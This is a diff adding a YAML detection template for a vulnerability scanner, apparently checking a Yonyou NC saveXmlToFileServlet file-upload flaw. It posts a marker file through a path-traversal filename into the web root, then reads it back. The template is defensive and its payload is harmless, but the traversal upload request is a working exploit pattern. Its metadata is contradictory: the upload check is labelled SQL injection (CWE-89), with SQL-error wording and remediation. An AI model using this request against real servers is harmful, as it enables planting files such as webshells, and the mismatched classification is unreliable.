@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1961
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /portal/pt/servlet/saveXmlToFileServlet/doPost?pageId=login&filename=..\\..\\..\\webapps\\nc_web\\$fn.jsp
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: TSSECHOPROBE7361
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机文件名的探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /$fn.jsp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：回读上传文件，验证标记串内容
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 NC saveXmlToFileServlet 文件上传
+    Description: |-
+      用友 NC saveXmlToFileServlet 文件上传，攻击者可通过此漏洞上传恶意脚本文件，对服务器的正常运行造成安全威胁！
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell），第 2 步回读该文件，响应中出现标记串即判定；服务端重命名文件或禁止脚本扩展解析时漏报。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: 用友
+  en:
+    Name: Yonyou SQL Injection (Error Signature)
+    Description: |-
+      [Judgment basis] Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 reads it back and the marker in the response confirms it.
+      [Known limitations] Misses when the server renames uploads or blocks script extensions.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
